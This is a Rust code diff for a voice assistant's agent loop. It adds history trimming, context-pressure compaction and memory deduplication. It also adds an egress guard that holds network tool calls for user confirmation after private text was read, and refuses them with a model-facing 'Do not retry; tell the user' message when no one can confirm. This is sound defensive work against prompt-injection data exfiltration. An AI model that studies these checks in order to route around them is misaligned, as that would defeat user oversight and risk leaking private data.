@@ -98,6 +98,10 @@ pub struct UserTurn {
     pub stt_confidence: Option<f32>,
     /// Detected spoken language, if known.
     pub language: Option<String>,
+    /// Whether the user can see a screen this turn (the overlay or a window). `false` adds the
+    /// `<channel screen="no"/>` note, so the model says the result itself instead of "I opened
+    /// it".
+    pub screen: bool,
 }
 
 impl UserTurn {
@@ -107,6 +111,7 @@ impl UserTurn {
             text: text.into(),
             stt_confidence: None,
             language: None,
+            screen: true,
         }
     }
 }
@@ -180,7 +185,17 @@ pub(crate) struct LoopConfig<'a> {
     /// Check that a reply claiming an action happened is backed by a tool result
     /// ([`claim_guard`]). On for the conversation only.
     pub claim_guard: bool,
+    /// The model's context window in tokens. A round whose request used more than
+    /// [`CONTEXT_PRESSURE_PERCENT`] of it has the older tool results shortened before the next
+    /// request, whatever [`compact_chars`](Self::compact_chars) says. 0 = no guard.
+    pub context_tokens: u32,
 }
+
+/// Percent of the context window above which old tool results are shortened at once.
+const CONTEXT_PRESSURE_PERCENT: u64 = 70;
+/// Recent tool rounds kept whole when the context is under pressure (fewer than
+/// [`KEEP_RECENT_TOOL_ROUNDS`]: space matters more than detail now).
+const PRESSURE_KEEP_ROUNDS: usize = 2;
 
 /// Old tool-result characters (outside the protected recent rounds) a conversation may pile up
 /// before they are shortened in one batch.
@@ -225,6 +240,11 @@ fn split_untrusted(content: &str) -> Option<(&str, &str)> {
 /// keeps its result) are left alone. A result wrapped as untrusted content stays wrapped, with the
 /// same source, so the model never sees an unclosed tag.
 pub(crate) fn compact_tool_results(history: &mut [Message], trigger: usize) -> bool {
+    compact_keeping(history, trigger, KEEP_RECENT_TOOL_ROUNDS)
+}
+
+/// [`compact_tool_results`] with the number of recent tool rounds to protect given.
+fn compact_keeping(history: &mut [Message], trigger: usize, keep_rounds: usize) -> bool {
     if trigger == 0 {
         return false;
     }
@@ -239,7 +259,7 @@ pub(crate) fn compact_tool_results(history: &mut [Message], trigger: usize) -> b
         })
         .map(|(i, _)| i)
         .collect();
-    let old = &rounds[..rounds.len().saturating_sub(KEEP_RECENT_TOOL_ROUNDS)];
+    let old = &rounds[..rounds.len().saturating_sub(keep_rounds)];
     let shortenable = |content: &str| {
         let len = content.chars().count();
         (len > SHORTEN_MIN_CHARS && !content.contains(STUB_PREFIX)).then_some(len)
@@ -453,11 +473,6 @@ async fn run_loop_counting(
     totals: &mut TokenTotals,
 ) -> Result<LoopEnd, AgentError> {
     let rounds = cfg.max_rounds.max(1);
-    let specs = if cfg.offer_tools {
-        cfg.registry.specs()
-    } else {
-        Vec::new()
-    };
     let mut spoken: Vec<String> = Vec::new();
     // Raised once an untrusted tool has returned; blocks sensitive tools for the rest of the turn.
     let mut taint = Taint::Clean;
@@ -466,10 +481,31 @@ async fn run_loop_counting(
     // Whether any tool call of this turn succeeded, and whether the claim guard already spoke.
     let mut tool_ok = false;
     let mut guard_used = false;
+    // The previous round's request filled the context window too far.
+    let mut context_pressure = false;
 
     for round_no in 1..=rounds {
         let last = round_no == rounds;
-        if compact_tool_results(history, cfg.compact_chars) {
+        // Read every round: `load_tools` appends a pack's tools, which the model may use from
+        // the next round on.
+        let specs = if cfg.offer_tools {
+            cfg.registry.specs()
+        } else {
+            Vec::new()
+        };
+        let shortened = if context_pressure {
+            let shortened = compact_keeping(history, 1, PRESSURE_KEEP_ROUNDS);
+            if shortened {
+                tracing::warn!(
+                    round = round_no,
+                    "context window nearly full; shortened tool results"
+                );
+            }
+            shortened
+        } else {
+            compact_tool_results(history, cfg.compact_chars)
+        };
+        if shortened {
             tracing::debug!(round = round_no, "older tool results shortened");
         }
         let request = ChatRequest {
@@ -510,6 +546,9 @@ async fn run_loop_counting(
         totals.cached += u64::from(round.cached_tokens);
         totals.output += u64::from(round.output_tokens);
         totals.reasoning += u64::from(round.reasoning_tokens);
+        context_pressure = cfg.context_tokens > 0
+            && u64::from(round.input_tokens) * 100
+                > u64::from(cfg.context_tokens) * CONTEXT_PRESSURE_PERCENT;
         if round.stop == StopReason::MaxTokens
             && round.calls.is_empty()
             && round.text.trim().is_empty()
@@ -817,10 +856,54 @@ fn stage_blocked_call(
         "{} (suggested after reading web content)",
         summary.trim_end()
     );
+    tracing::info!(tool = %call.name, "sensitive call staged for confirmation after untrusted content");
+    ctx.stage(staged_call_action(tool, call, description, ctx))
+}
+
+/// The error for an egress call that must ask first, in a context that cannot ask.
+const BLOCKED_BY_EGRESS: &str = "Blocked for safety: private text was read this turn, and this call would send something over the internet. Do not retry; tell the user.";
+
+/// What to ask before a call that reaches the network, when private text was read this turn or
+/// in the previous two (the egress guard); `None` when it may go ahead: the tool does not reach
+/// the network, nothing private was read, or the user said the address or the words themself
+/// this turn. Built by code from the call, never from the model's words.
+fn egress_question(tool: &dyn Tool, call: &PendingCall, ctx: &ToolContext) -> Option<String> {
+    if !tool.egress() || !ctx.private_read() || call.input.get("__invalid_arguments").is_some() {
+        return None;
+    }
+    let (shown, said) = match tool.egress_target(&call.input) {
+        Some(t) => (t.shown, Some(t.said)),
+        None => (format!("call the outside tool {}", call.name), None),
+    };
+    if said.is_some_and(|said| ctx.user_said(&said)) {
+        return None;
+    }
+    let private = ctx.private_names();
+    let reason = if private.is_empty() {
+        "I read private text a moment ago".to_owned()
+    } else {
+        crate::tools::trust::taint_reason(&private)
+    };
+    let mut chars = shown.chars();
+    let shown = chars
+        .next()
+        .map(|c| c.to_uppercase().chain(chars).collect::<String>())
+        .unwrap_or_default();
+    Some(crate::tools::trust::add_reason(&shown, &reason))
+}
+
+/// The action that runs `call` once, after the user's yes (same timeout and cancel rules as the
+/// normal path, but with no way to stage anything further).
+fn staged_call_action(
+    tool: &Arc<dyn Tool>,
+    call: &PendingCall,
+    description: String,
+    ctx: &ToolContext,
+) -> PendingAction {
     let (tool, input, name) = (Arc::clone(tool), call.input.clone(), call.name.clone());
     let mut run_ctx = ctx.clone();
     run_ctx.confirm = None;
-    let action = PendingAction::new(&call.name, description, move |cancel| async move {
+    PendingAction::new(&call.name, description, move |cancel| async move {
         run_ctx.cancel = cancel;
         let limit = tool.timeout();
         let result = tokio::select! {
@@ -834,9 +917,7 @@ fn stage_blocked_call(
             },
         };
         result.map(|text| text.trim().trim_end_matches('.').to_owned())
-    });
-    tracing::info!(tool = %call.name, "sensitive call staged for confirmation after untrusted content");
-    ctx.stage(action)
+    })
 }
 
 /// Run every call of a round concurrently. Returns `None` if the user cancelled.
@@ -865,16 +946,6 @@ async fn run_tools(
                 })
         })
         .collect();
-    for ((call, tool), blocked) in calls.iter().zip(&tools).zip(&blocked) {
-        if *blocked {
-            continue;
-        }
-        let hint = tool.as_ref().and_then(|t| t.spoken_hint(&call.input));
-        cfg.emit(AgentEvent::ToolStarted {
-            name: call.name.clone(),
-            hint,
-        });
-    }
     let sources: Vec<Option<Source>> = tools
         .iter()
         .zip(calls)
@@ -890,9 +961,42 @@ async fn run_tools(
             ctx.note_taint_from(&call.name, *source);
         }
     }
+    // The egress guard: a call that reaches the network after private text was read (this turn,
+    // siblings of this round included, or the two turns before) asks first.
+    let egress: Vec<Option<String>> = tools
+        .iter()
+        .zip(calls)
+        .zip(&blocked)
+        .map(|((t, call), blocked)| {
+            t.as_ref()
+                .filter(|_| !blocked)
+                .and_then(|t| egress_question(t.as_ref(), call, ctx))
+        })
+        .collect();
+    for (((call, tool), blocked), held) in calls.iter().zip(&tools).zip(&blocked).zip(&egress) {
+        if *blocked || held.is_some() {
+            continue;
+        }
+        let hint = tool.as_ref().and_then(|t| t.spoken_hint(&call.input));
+        cfg.emit(AgentEvent::ToolStarted {
+            name: call.name.clone(),
+            hint,
+        });
+    }
     let staged_now = AtomicUsize::new(0);
     let staged_now = &staged_now;
-    let futures = calls.iter().zip(tools).zip(blocked).map(|((call, tool), blocked)| async move {
+    let futures = calls.iter().zip(tools).zip(blocked).zip(egress).map(|(((call, tool), blocked), held)| async move {
+        if let (Some(tool), Some(question)) = (&tool, held) {
+            if ctx.confirm.is_none() {
+                tracing::warn!(tool = %call.name, "egress after a private read refused");
+                return Err(AgentError::Tool(BLOCKED_BY_EGRESS.into()));
+            }
+            if staged_now.fetch_add(1, AtomicOrdering::SeqCst) >= MAX_TAINT_STAGED_PER_ROUND {
+                return Err(AgentError::tool(TOO_MANY_STAGED));
+            }
+            tracing::info!(tool = %call.name, "network call staged after a private read");
+            return ctx.stage(staged_call_action(tool, call, question, ctx));
+        }
         if blocked {
             if let Some(tool) = &tool
                 && let Some(summary) = tool.confirm_summary(&call.input)
@@ -905,6 +1009,7 @@ async fn run_tools(
             tracing::warn!(tool = %call.name, "sensitive tool blocked after untrusted content");
             return Err(AgentError::Tool(BLOCKED_BY_TAINT.into()));
         }
+        let tool_known = tool.is_some();
         let result = match tool {
             None => Err(AgentError::tool(format!("unknown tool `{}`", call.name))),
             Some(_) if call.input.get("__invalid_arguments").is_some() => {
@@ -924,6 +1029,10 @@ async fn run_tools(
                 }
             }
         };
+        if tool_known && call.input.get("__invalid_arguments").is_none() {
+            // One line per call in the usage log, for `emily usage --tools`.
+            emily_core::usage::record_tool(&call.name);
+        }
         if let Err(e) = &result {
             tracing::debug!(tool = %call.name, error = %e, "tool call failed");
         }
@@ -970,9 +1079,22 @@ async fn run_tools(
 // History management
 // ---------------------------------------------------------------------------------------------
 
-/// Whether `m` starts a user turn (a user message that is not just tool results).
+/// Whether `m` is one of the agent's own mid-turn notes ([`LENGTH_NUDGE`], the claim guard's
+/// note): sent as user messages, but part of the turn that is running, not the user speaking.
+fn is_agent_note(m: &Message) -> bool {
+    m.role == Role::User
+        && matches!(
+            m.content.as_slice(),
+            [ContentPart::Text { text }]
+                if text == LENGTH_NUDGE || text == claim_guard::UNBACKED_CLAIM_NOTE
+        )
+}
+
+/// Whether `m` starts a user turn (a user message that is not just tool results, and not one of
+/// the agent's own notes).
 fn is_turn_start(m: &Message) -> bool {
     m.role == Role::User
+        && !is_agent_note(m)
         && !m
             .content
             .iter()
@@ -992,38 +1114,89 @@ fn strip_thinking(messages: &mut [Message]) {
     }
 }
 
-/// Where [`trim_history`] cuts down to once the history is over its limit, in percent of the
-/// limit. Dropping one turn at a time would shift the whole history on every turn at the cap and
+/// Where [`trim_history`] cuts down to once the history is over a limit, in percent of the
+/// limits. Dropping one turn at a time would shift the whole history on every turn at the cap and
 /// miss the provider's prompt cache each time; cutting to a low-water mark keeps the prefix
 /// byte-identical for the turns that follow.
-const TRIM_LOW_WATER_PERCENT: usize = 70;
+const TRIM_LOW_WATER_PERCENT: usize = 60;
 
-/// When more than `max` messages are kept, drop whole turns from the front down to
-/// [`TRIM_LOW_WATER_PERCENT`] of `max` (never below the newest turn). Cutting only at user-turn
-/// boundaries keeps every `tool_use`/`tool_result` pair together and the history starting with a
-/// user message. Returns how many messages were dropped.
-pub(crate) fn trim_history(history: &mut Vec<Message>, max: usize) -> usize {
+/// Characters a message adds to a request: its text, tool results and tool-call arguments
+/// (reasoning is not counted: it is stripped once the turn is over).
+fn message_chars(m: &Message) -> usize {
+    m.content
+        .iter()
+        .map(|p| match p {
+            ContentPart::Text { text } => text.chars().count(),
+            ContentPart::ToolResult { content, .. } => content.chars().count(),
+            ContentPart::ToolUse { input, .. } => input.to_string().chars().count(),
+            _ => 0,
+        })
+        .sum()
+}
+
+/// When more than `max` messages or `max_chars` characters are kept, drop whole turns from the
+/// front down to [`TRIM_LOW_WATER_PERCENT`] of both limits (never below the newest turn). Cutting
+/// only at user-turn boundaries keeps every `tool_use`/`tool_result` pair together and the
+/// history starting with a user message. Returns the dropped messages, oldest first.
+pub(crate) fn trim_history(
+    history: &mut Vec<Message>,
+    max: usize,
+    max_chars: usize,
+) -> Vec<Message> {
     let max = max.max(2);
-    if history.len() <= max {
-        return 0;
+    let len = history.len();
+    // `from_end[i]` = characters of `history[i..]`.
+    let mut from_end = vec![0usize; len + 1];
+    for i in (0..len).rev() {
+        from_end[i] = from_end[i + 1] + message_chars(&history[i]);
+    }
+    if len <= max && from_end[0] <= max_chars {
+        return Vec::new();
     }
     let low = (max * TRIM_LOW_WATER_PERCENT / 100).max(2);
-    let len = history.len();
+    let low_chars = max_chars.saturating_mul(TRIM_LOW_WATER_PERCENT) / 100;
     let boundaries: Vec<usize> = (1..len).filter(|&i| is_turn_start(&history[i])).collect();
-    // The earliest cut that reaches the low-water mark, else one that at least fits the limit,
+    // The earliest cut that reaches the low-water marks, else one that at least fits the limits,
     // else keep only the newest turn (one indivisible turn may exceed both).
-    let cut = [low, max]
+    let cut = [(low, low_chars), (max, max_chars)]
         .into_iter()
-        .find_map(|limit| boundaries.iter().copied().find(|&i| len - i <= limit))
+        .find_map(|(limit, limit_chars)| {
+            boundaries
+                .iter()
+                .copied()
+                .find(|&i| len - i <= limit && from_end[i] <= limit_chars)
+        })
         .or_else(|| boundaries.last().copied());
     match cut {
-        Some(idx) => {
-            history.drain(..idx);
-            idx
-        }
-        None => 0,
+        Some(idx) => history.drain(..idx).collect(),
+        None => Vec::new(),
     }
 }
+
+/// The text-only form of `dropped` for the session archive: text parts only (no tool calls,
+/// results or reasoning), messages left empty skipped, the agent's own notes skipped.
+fn archive_form(dropped: Vec<Message>) -> Vec<Message> {
+    dropped
+        .into_iter()
+        .filter(|m| !is_agent_note(m) && m.text() != FAILED_AFTER_TOOLS_NOTE)
+        .filter_map(|m| {
+            let content: Vec<ContentPart> = m
+                .content
+                .into_iter()
+                .filter(|p| matches!(p, ContentPart::Text { text } if !text.trim().is_empty()))
+                .collect();
+            (!content.is_empty()).then_some(Message {
+                role: m.role,
+                content,
+            })
+        })
+        .collect()
+}
+
+/// Characters of text the session archive may hold; the oldest messages go first. Kept equal to
+/// the consolidation transcript cap (`TRANSCRIPT_CHARS` in `emily-memory`): older text would
+/// be cut there anyway.
+const ARCHIVE_MAX_CHARS: usize = 60_000;
 
 // ---------------------------------------------------------------------------------------------
 // Agent
@@ -1060,11 +1233,24 @@ pub struct Agent {
     /// The taint sources of the last [`TAINT_MEMORY_TURNS`] user turns that ran the model, oldest
     /// first. Turns answered by code (a confirmation) read nothing and do not age it.
     taint_ring: VecDeque<Vec<String>>,
+    /// For the same turns as `taint_ring`: whether each read private text (the egress guard).
+    private_ring: VecDeque<bool>,
     /// Where the latest exchange starts in `history`: its length when that user turn began. `None`
     /// once the exchange is gone (the turn failed and was rolled back, or trimming dropped it).
     exchange_start: Option<usize>,
     /// Extra per-turn notes from outside the agent (plugins), after the background-task note.
     turn_notes: Option<Arc<dyn TurnNotes>>,
+    /// Text of the turns [`Agent::trim`] dropped from `history` during this session, oldest
+    /// first, so that [`Agent::end_session`] still hands them to memory consolidation. Capped at
+    /// [`ARCHIVE_MAX_CHARS`].
+    archive: Vec<Message>,
+    /// Ids of the memories already injected into the history this session ("relevant
+    /// memories"), so the same ones are not repeated every turn. Cleared when trimming drops the
+    /// messages that held them.
+    shown_memory_ids: HashSet<String>,
+    /// The ids of `shown_memory_ids` that the latest user turn added, so they can be forgotten
+    /// when that turn is taken back out of the history.
+    turn_memory_ids: Vec<String>,
 }
 
 /// Short notes for the model's next user message, kept at its end so the cached prompt prefix
@@ -1079,6 +1265,9 @@ const TAINT_MEMORY_TURNS: usize = 2;
 
 /// Spoken when the model ends a turn without any final text after tools ran or failed.
 pub const FALLBACK_EN: &str = "Sorry, I couldn't finish that.";
+/// Recorded as the reply of a turn whose model call failed after tools had already run.
+const FAILED_AFTER_TOOLS_NOTE: &str =
+    "[The reply failed after the tool calls above ran; they were not undone.]";
 /// Said when the model returned nothing at all (no tools, no text).
 pub const FALLBACK_EMPTY_EN: &str = "Sorry, I have no answer for that. Could you ask again?";
 fn new_session_id() -> String {
@@ -1114,8 +1303,12 @@ impl Agent {
             user_turns: 0,
             confirm: Arc::new(ConfirmRegistry::new()),
             taint_ring: VecDeque::new(),
+            private_ring: VecDeque::new(),
             exchange_start: None,
             turn_notes: None,
+            archive: Vec::new(),
+            shown_memory_ids: HashSet::new(),
+            turn_memory_ids: Vec::new(),
         }
     }
 
@@ -1228,20 +1421,62 @@ impl Agent {
             return false;
         }
         self.history.truncate(start);
+        self.forget_turn_memories();
         self.exchange_start = None;
         self.user_turns = self.user_turns.saturating_sub(1);
         true
     }
 
-    /// Trim the history to its limit, keeping `exchange_start` pointing at the same message.
-    fn trim(&mut self) {
-        let dropped = trim_history(&mut self.history, self.cfg.agent.max_history_messages);
-        self.exchange_start = self.exchange_start.and_then(|s| s.checked_sub(dropped));
+    /// The latest user turn left the history: the memories it carried may be shown again.
+    fn forget_turn_memories(&mut self) {
+        for id in std::mem::take(&mut self.turn_memory_ids) {
+            self.shown_memory_ids.remove(&id);
+        }
     }
 
-    /// Reset and return the finished history for consolidation (`None` if no user turn happened).
+    /// Trim the history to its limits, keeping `exchange_start` pointing at the same message.
+    /// What is dropped goes to the archive as text. The cache of the provider breaks at the cut
+    /// anyway, so old tool results are shortened in the same step.
+    fn trim(&mut self) {
+        // Shortening old tool results may be enough to get under the size limit, and costs less
+        // than forgetting whole turns.
+        let chars: usize = self.history.iter().map(message_chars).sum();
+        if chars > self.cfg.agent.max_history_chars {
+            compact_tool_results(&mut self.history, 1);
+        }
+        let dropped = trim_history(
+            &mut self.history,
+            self.cfg.agent.max_history_messages,
+            self.cfg.agent.max_history_chars,
+        );
+        if dropped.is_empty() {
+            return;
+        }
+        self.exchange_start = self
+            .exchange_start
+            .and_then(|s| s.checked_sub(dropped.len()));
+        self.shown_memory_ids.clear();
+        self.archive.extend(archive_form(dropped));
+        self.cap_archive();
+        compact_tool_results(&mut self.history, 1);
+    }
+
+    /// Drop the oldest archived messages until the archive fits [`ARCHIVE_MAX_CHARS`].
+    fn cap_archive(&mut self) {
+        let mut total: usize = self.archive.iter().map(message_chars).sum();
+        let mut drop = 0;
+        while total > ARCHIVE_MAX_CHARS && drop < self.archive.len() {
+            total -= message_chars(&self.archive[drop]);
+            drop += 1;
+        }
+        self.archive.drain(..drop);
+    }
+
+    /// Reset and return the finished conversation for consolidation: the archived turns the
+    /// history had outgrown, then the history (`None` if no user turn happened).
     pub fn end_session(&mut self) -> Option<Vec<Message>> {
-        let finished = std::mem::take(&mut self.history);
+        let mut finished = std::mem::take(&mut self.archive);
+        finished.append(&mut self.history);
         self.reset();
         finished.iter().any(is_turn_start).then_some(finished)
     }
@@ -1249,19 +1484,57 @@ impl Agent {
     /// Forget the conversation and rebuild the system prompt on the next turn.
     pub fn reset(&mut self) {
         self.history.clear();
+        self.archive.clear();
+        self.shown_memory_ids.clear();
         self.session = None;
         self.session_id = new_session_id();
         self.last_activity = None;
         self.confirm.clear();
         self.taint_ring.clear();
+        self.private_ring.clear();
         self.exchange_start = None;
         self.tools.reset_session();
     }
 
+    /// Note that something happened in the conversation that never reached the agent (a plugin
+    /// answered a turn, a background task was announced), so the session is not idle. Does
+    /// nothing when there is no session.
+    pub fn touch(&mut self) {
+        self.touch_at(Instant::now());
+    }
+
+    /// How long the conversation has been idle; `None` when there is no session.
+    pub fn idle_for(&self) -> Option<Duration> {
+        self.last_activity.map(|t| t.elapsed())
+    }
+
+    fn touch_at(&mut self, now: Instant) {
+        if self.last_activity.is_some() {
+            self.last_activity = Some(now);
+        }
+    }
+
     /// If idle longer than `agent.session_timeout_mins`, end the session and return its history.
+    /// A running background task counts as activity: the session stays, and its idle time
+    /// starts over when the task ends.
     pub fn expire_if_idle(&mut self) -> Option<Vec<Message>> {
+        self.expire_if_idle_at(Instant::now())
+    }
+
+    fn expire_if_idle_at(&mut self, now: Instant) -> Option<Vec<Message>> {
+        if self
+            .tools
+            .jobs
+            .as_ref()
+            .is_some_and(JobRegistry::is_running)
+        {
+            self.touch_at(now);
+            return None;
+        }
         let timeout = Duration::from_secs(self.cfg.agent.session_timeout_mins.saturating_mul(60));
-        let idle = self.last_activity.is_some_and(|t| t.elapsed() > timeout);
+        let idle = self
+            .last_activity
+            .is_some_and(|t| now.saturating_duration_since(t) > timeout);
         if idle { self.end_session() } else { None }
     }
 
@@ -1271,8 +1544,9 @@ impl Agent {
         {
             return Arc::clone(s);
         }
+        // Only the core and always-on tools: tools of loaded packs never change the prompt.
         let specs = if offers_tools {
-            self.tools.specs()
+            self.tools.core_specs()
         } else {
             Vec::new()
         };
@@ -1333,8 +1607,22 @@ impl Agent {
         let offer_tools = profile.tools && !self.tools.is_empty();
         let session = self.session_prompt(offer_tools);
 
+        // Memories already in the prompt or injected earlier in this conversation are not sent
+        // again; the model still has them in its history.
+        self.trim();
         let relevant = match &self.memory {
-            Some(m) => m.relevant_block(&turn.text, &session.block_ids, RELEVANT_MEMORY_LIMIT),
+            Some(m) => {
+                let exclude: HashSet<String> = session
+                    .block_ids
+                    .union(&self.shown_memory_ids)
+                    .cloned()
+                    .collect();
+                let (block, ids) =
+                    m.relevant_block_ids(&turn.text, &exclude, RELEVANT_MEMORY_LIMIT);
+                self.shown_memory_ids.extend(ids.iter().cloned());
+                self.turn_memory_ids = ids;
+                block
+            }
             None => String::new(),
         };
         let mut wrapped = prompt::wrap_user_turn(&turn, &relevant, self.cfg.stt.low_confidence);
@@ -1342,6 +1630,10 @@ impl Agent {
         // same): the model must not answer "is it running?" from memory.
         if let Some(note) = self.tools.job_note() {
             wrapped.push_str(&format!("\n<background_task>{note}</background_task>"));
+        }
+        if let Some(note) = prompt::channel_note(&turn) {
+            wrapped.push('\n');
+            wrapped.push_str(note);
         }
         if let Some(extra) = &self.turn_notes {
             for (tag, text) in extra.notes() {
@@ -1352,7 +1644,6 @@ impl Agent {
             wrapped = format!("{PENDING_CANCELLED_NOTE}\n{wrapped}");
         }
 
-        self.trim();
         let turn_start = self.history.len();
         self.exchange_start = Some(turn_start);
         self.history.push(Message::user_text(wrapped));
@@ -1374,6 +1665,7 @@ impl Agent {
             progress: self.progress.clone(),
             confirm: Some(Arc::clone(&self.confirm)),
             taint: Arc::default(),
+            prior_private: self.private_ring.iter().any(|&p| p),
             prior_taint: Arc::new(self.taint_ring.iter().flatten().fold(
                 Vec::new(),
                 |mut all, s| {
@@ -1401,6 +1693,7 @@ impl Agent {
             usage_source: "conversation",
             compact_chars: CONVERSATION_COMPACT_CHARS,
             claim_guard: true,
+            context_tokens: profile.context_tokens,
         };
         let result = run_loop(&loop_cfg, &mut self.history, &ctx).await;
         self.last_activity = Some(Instant::now());
@@ -1408,9 +1701,13 @@ impl Agent {
         while self.taint_ring.len() > TAINT_MEMORY_TURNS {
             self.taint_ring.pop_front();
         }
+        self.private_ring.push_back(!ctx.private_names().is_empty());
+        while self.private_ring.len() > TAINT_MEMORY_TURNS {
+            self.private_ring.pop_front();
+        }
         if result.is_ok() {
             // Reasoning is only needed within the turn that produced it.
-            strip_thinking(&mut self.history[..turn_start]);
+            strip_thinking(&mut self.history);
         }
 
         match result {
@@ -1445,6 +1742,7 @@ impl Agent {
                     // still dropped from history, so the next request starts clean.
                     tracing::warn!("model produced no text; dropping the turn from history");
                     self.history.truncate(turn_start);
+                    self.forget_turn_memories();
                     self.exchange_start = None;
                     let _ = events.send(AgentEvent::TextDelta(FALLBACK_EMPTY_EN.to_owned()));
                     text = FALLBACK_EMPTY_EN.to_owned();
@@ -1459,11 +1757,35 @@ impl Agent {
                 Ok(TurnOutcome::Cancelled { partial_text })
             }
             Err(e) => {
-                self.history.truncate(turn_start);
-                self.exchange_start = None;
+                self.roll_back_failed_turn(turn_start, &turn.text);
                 Err(e)
             }
         }
+    }
+
+    /// The model call failed part-way through the turn that began at `turn_start`.
+    ///
+    /// If no tool ran, the whole turn is taken out of the history, so the user can say it again.
+    /// If tools ran, their effects stand, so the history is cut back to just after the last
+    /// tool result (every call keeps its result) and a note says the reply never came: a retry
+    /// then knows what was already done instead of doing it twice.
+    fn roll_back_failed_turn(&mut self, turn_start: usize, user_text: &str) {
+        let last_result = self.history[turn_start..].iter().rposition(|m| {
+            m.content
+                .iter()
+                .any(|p| matches!(p, ContentPart::ToolResult { .. }))
+        });
+        self.exchange_start = None;
+        let Some(offset) = last_result else {
+            self.history.truncate(turn_start);
+            self.forget_turn_memories();
+            return;
+        };
+        self.history.truncate(turn_start + offset + 1);
+        strip_thinking(&mut self.history);
+        self.history
+            .push(Message::assistant_text(FAILED_AFTER_TOOLS_NOTE));
+        self.log_turn(user_text, FAILED_AFTER_TOOLS_NOTE);
     }
 
     /// Finish a turn with a reply built by code (the outcome of a confirmation), without the
@@ -1476,6 +1798,7 @@ impl Agent {
         question: bool,
     ) -> TurnOutcome {
         self.trim();
+        self.turn_memory_ids.clear();
         self.exchange_start = Some(self.history.len());
         let wrapped = prompt::wrap_user_turn(turn, "", self.cfg.stt.low_confidence);
         self.history.push(Message::user_text(wrapped));
@@ -1824,10 +2147,11 @@ mod tests {
         let h = agent.history();
         assert_eq!(h.len(), 4);
         assert_valid(h);
-        // Assistant tool message keeps order: text, thinking, tool_use.
+        // The reasoning went back to the model within the turn and is stripped once it is over:
+        // the stored message keeps text, tool_use.
         assert!(matches!(h[1].content[0], ContentPart::Text { .. }));
-        assert!(matches!(h[1].content[1], ContentPart::Thinking { .. }));
-        assert!(matches!(h[1].content[2], ContentPart::ToolUse { .. }));
+        assert!(matches!(h[1].content[1], ContentPart::ToolUse { .. }));
+        assert_eq!(h[1].content.len(), 2);
         assert_eq!(
             h[2].content,
             [ContentPart::ToolResult {
@@ -1841,6 +2165,12 @@ mod tests {
         let reqs = provider.requests();
         assert_eq!(reqs.len(), 2);
         assert_eq!(reqs[1].messages.len(), 3 + CONTEXT_MESSAGES);
+        // Within the turn the second request still carried the reasoning (order: text,
+        // thinking, tool_use).
+        let sent = &reqs[1].messages[1 + CONTEXT_MESSAGES].content;
+        assert!(matches!(sent[0], ContentPart::Text { .. }));
+        assert!(matches!(sent[1], ContentPart::Thinking { .. }));
+        assert!(matches!(sent[2], ContentPart::ToolUse { .. }));
     }
 
     #[tokio::test]
@@ -2374,7 +2704,7 @@ mod tests {
                 }
             }
             let before = h.len();
-            trim_history(&mut h, max);
+            trim_history(&mut h, max, usize::MAX);
             assert_valid(&h);
             assert!(h.len() <= before);
             // Either within the limit or a single (indivisible) turn remains.
@@ -2392,7 +2722,7 @@ mod tests {
     #[test]
     fn trimming_keeps_an_oversized_single_turn_whole() {
         let mut h = tool_turn(0);
-        trim_history(&mut h, 2);
+        trim_history(&mut h, 2, usize::MAX);
         assert_eq!(h.len(), 4);
         assert_valid(&h);
     }
@@ -2400,10 +2730,10 @@ mod tests {
     #[test]
     fn trimming_is_a_noop_under_the_limit() {
         let mut h = tool_turn(0);
-        trim_history(&mut h, 40);
+        trim_history(&mut h, 40, usize::MAX);
         assert_eq!(h.len(), 4);
         let mut empty: Vec<Message> = Vec::new();
-        trim_history(&mut empty, 4);
+        trim_history(&mut empty, 4, usize::MAX);
         assert!(empty.is_empty());
     }
 
@@ -2416,7 +2746,7 @@ mod tests {
         let mut stable_run = 0;
         let mut longest_run = 0;
         for n in 0..60 {
-            let dropped = trim_history(&mut h, max);
+            let dropped = trim_history(&mut h, max, usize::MAX).len();
             if dropped > 0 {
                 cuts += 1;
                 stable_run = 0;
@@ -2440,7 +2770,7 @@ mod tests {
             // The newest turn is never dropped.
             assert_eq!(h.last().unwrap().text(), format!("answer {n}"));
         }
-        // 4-message turns, 20 -> 14: a cut about every 3 turns, not every turn.
+        // 4-message turns, 20 -> 12: a cut about every 3 turns, not every turn.
         assert!(cuts <= 60 / 2, "{cuts} cuts");
         assert!(longest_run >= 2, "prefix never stable for 2 turns");
     }
@@ -2544,6 +2874,7 @@ mod tests {
             text: "whether in hanoi".into(),
             stt_confidence: Some(0.4),
             language: Some("en".into()),
+            screen: true,
         };
         agent
             .run_turn(turn, tx, CancellationToken::new())
@@ -3510,6 +3841,7 @@ mod tests {
             text: "yes".into(),
             stt_confidence: Some(0.05),
             language: None,
+            screen: true,
         };
         let res = agent
             .run_turn(unsure, tx, CancellationToken::new())
@@ -4001,6 +4333,308 @@ mod tests {
         );
     }
 
+    // ---- tool packs -------------------------------------------------------------------------
+
+    /// A tool of an on-demand pack; counts its calls.
+    struct Quote(Arc<std::sync::atomic::AtomicU32>);
+    #[async_trait]
+    impl Tool for Quote {
+        fn spec(&self) -> ToolSpec {
+            ToolSpec {
+                name: "quote".into(),
+                description: "quote".into(),
+                input_schema: json!({"type": "object"}),
+            }
+        }
+        async fn call(&self, _: Value, _: &ToolContext) -> Result<String, AgentError> {
+            self.0.fetch_add(1, std::sync::atomic::Ordering::SeqCst);
+            Ok("182 dollars".into())
+        }
+    }
+
+    fn tool_names(req: &emily_llm::ChatRequest) -> Vec<String> {
+        req.tools.iter().map(|t| t.name.clone()).collect()
+    }
+
+    fn pack_agent(
+        script: Vec<Reply>,
+    ) -> (
+        Agent,
+        Arc<ScriptedProvider>,
+        Arc<std::sync::atomic::AtomicU32>,
+    ) {
+        let runs = Arc::new(std::sync::atomic::AtomicU32::new(0));
+        let provider = ScriptedProvider::sequence(script);
+        let tools = ToolRegistry::with_test_pack(
+            vec![Arc::new(Echo { barrier: None })],
+            "finance",
+            vec![Arc::new(Quote(runs.clone()))],
+            "apps",
+        );
+        (
+            agent_with(Config::default(), provider.clone(), tools),
+            provider,
+            runs,
+        )
+    }
+
+    #[tokio::test]
+    async fn load_tools_appends_the_pack_for_the_next_round_and_the_prompt_stays_put() {
+        let (mut agent, provider, runs) = pack_agent(vec![
+            tool_turn_reply(vec![call("a", "load_tools", json!({"pack": "finance"}))]),
+            tool_turn_reply(vec![call("b", "quote", json!({}))]),
+            answer("182 dollars."),
+        ]);
+        run(&mut agent, "what is the stock price").await.0.unwrap();
+        let reqs = provider.requests();
+        assert_eq!(tool_names(&reqs[0]), ["echo", "load_tools"]);
+        // Appended at the end: what came before is the same, in the same order.
